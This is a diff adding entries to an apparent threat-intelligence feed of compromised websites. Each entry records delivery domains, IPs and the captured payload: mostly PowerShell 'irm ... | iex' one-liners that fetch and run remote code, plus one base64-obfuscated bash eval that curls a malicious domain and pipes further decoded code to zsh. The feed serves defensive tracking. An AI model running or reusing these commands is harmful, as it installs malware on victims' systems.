@@ -230,5 +230,341 @@
     ],
     "ReportId": "cmx14qlbl06850omlz2oaz287",
     "ScannedAt": "2026-11-29T00:57:32.305000+00:00"
+  },
+  {
+    "UrlDomain": "www.legalreality.sk",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/5d8aab780283c5b1"
+    ],
+    "IP": [
+      "37.9.175.157"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/5d8aab780283c5b1')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/5d8aab780283c5b1"
+    ],
+    "ReportId": "cmx15wqgc07ej0oml78gl6ut7",
+    "ScannedAt": "2026-11-29T01:30:18.367000+00:00"
+  },
+  {
+    "UrlDomain": "roofhit.com",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/9182cb1d2e32bddb"
+    ],
+    "IP": [
+      "51.79.37.180"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/9182cb1d2e32bddb')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/9182cb1d2e32bddb"
+    ],
+    "ReportId": "cmx15twvq07bu0oml98wvgtbt",
+    "ScannedAt": "2026-11-29T01:28:06.916000+00:00"
+  },
+  {
+    "UrlDomain": "aliveinroswell.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "107.180.34.104"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/f040-4a05-a5c2-028278c5e7aa/-/raw/main/8a64-bd243eb92d97 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/f040-4a05-a5c2-028278c5e7aa/-/raw/main/8a64-bd243eb92d97"
+    ],
+    "ReportId": "cmx15suy107ba0omlmz9wna8e",
+    "ScannedAt": "2026-11-29T01:27:17.732000+00:00"
+  },
+  {
+    "UrlDomain": "inksightpublishers.com",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/818d8759cf847792"
+    ],
+    "IP": [
+      "77.37.83.159"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/818d8759cf847792')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/818d8759cf847792"
+    ],
+    "ReportId": "cmx15f16306wf0omlu1dcobgr",
+    "ScannedAt": "2026-11-29T01:16:32.591000+00:00"
+  },
+  {
+    "UrlDomain": "touchinglivesinc.org",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "mon-blanc-02.cfd"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "91.108.98.42"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/600c7da1bae18441",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/600c7da1bae18441'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/600c7da1bae18441"
+    ],
+    "ReportId": "cmx15edwy06uk0omlzgvs1qs3",
+    "ScannedAt": "2026-11-29T01:16:02.434000+00:00"
+  },
+  {
+    "UrlDomain": "www.bebfuorigrotta.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.106.20"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/82b974e31e5f312f",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29931914",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=6c720afc26340f39e9f29e7b7f48d8581b0b5f3c1f4d4716&amp;_v=29931914",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/82b974e31e5f312f'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/82b974e31e5f312f"
+    ],
+    "ReportId": "cmx15dgjm06th0oml2be31o05",
+    "ScannedAt": "2026-11-29T01:15:19.218000+00:00"
+  },
+  {
+    "UrlDomain": "cutesquares.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "82.29.81.67"
+    ],
+    "Related": [],
+    "Payload": "_0475=7c627f1f;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2NvZGVzLXZlcmkuYmVlci9wLzQyY2UyOTEzNjU2MWRkYTQ1MTFjZDhmODZiMjg2NTk5ZDBhZmMyOGQ1NjJiOGZiYmJkNDZhNDdmZDU3ZTFiMDYnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx15cblb06rm0oml314ftdx1",
+    "ScannedAt": "2026-11-29T01:14:26.158000+00:00"
+  },
+  {
+    "UrlDomain": "www.itscostruzioni.it",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.110.26"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/f072edaaf0267d85",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/f072edaaf0267d85'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/f072edaaf0267d85"
+    ],
+    "ReportId": "cmx15bbe506qw0omle9y45z0x",
+    "ScannedAt": "2026-11-29T01:13:39.244000+00:00"
+  },
+  {
+    "UrlDomain": "supplementstation.in",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "91.108.98.253"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/ff9fd1f2d506d298",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/ff9fd1f2d506d298'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/ff9fd1f2d506d298"
+    ],
+    "ReportId": "cmx15aq6406od0oml65iiwk04",
+    "ScannedAt": "2026-11-29T01:13:11.709000+00:00"
+  },
+  {
+    "UrlDomain": "www.caseinumbria.com",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "http://timelevel12.com/big"
+    ],
+    "IP": [
+      "89.46.108.68"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/bee93eae5f14eb1b",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29931912",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/bee93eae5f14eb1b'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/bee93eae5f14eb1b"
+    ],
+    "ReportId": "cmx159z2806nq0omlwkop7ruc",
+    "ScannedAt": "2026-11-29T01:12:36.612000+00:00"
+  },
+  {
+    "UrlDomain": "royaltouchimpact.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "93.127.179.60"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/a4762c31263a8b4d",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/a4762c31263a8b4d'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/a4762c31263a8b4d"
+    ],
+    "ReportId": "cmx158dib06lx0omlft7w1ngo",
+    "ScannedAt": "2026-11-29T01:11:22.017000+00:00"
+  },
+  {
+    "UrlDomain": "horkyboty.cz",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "83.167.244.202"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/d1b5a1d0585dc188",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/d1b5a1d0585dc188'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/d1b5a1d0585dc188"
+    ],
+    "ReportId": "cmx157r9w06ki0omledwft4z0",
+    "ScannedAt": "2026-11-29T01:10:53.103000+00:00"
+  },
+  {
+    "UrlDomain": "www.techaway.it",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.107.15"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/b605fc9221f5dda1",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/b605fc9221f5dda1'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/b605fc9221f5dda1"
+    ],
+    "ReportId": "cmx157jwq06jw0omlqal5wj5f",
+    "ScannedAt": "2026-11-29T01:10:43.671000+00:00"
+  },
+  {
+    "UrlDomain": "www.kiwirent.sk",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/c947372db44edb96"
+    ],
+    "IP": [
+      "37.9.175.181"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/c947372db44edb96')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/c947372db44edb96"
+    ],
+    "ReportId": "cmx155wdm06fw0omlpswl4hxg",
+    "ScannedAt": "2026-11-29T01:09:26.507000+00:00"
+  },
+  {
+    "UrlDomain": "itc-tunisia.net",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/5308728171fced2d"
+    ],
+    "IP": [
+      "51.210.181.194"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/5308728171fced2d')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/5308728171fced2d"
+    ],
+    "ReportId": "cmx1559xz06ed0omlyyfxdl0z",
+    "ScannedAt": "2026-11-29T01:08:57.427000+00:00"
   }
 ]
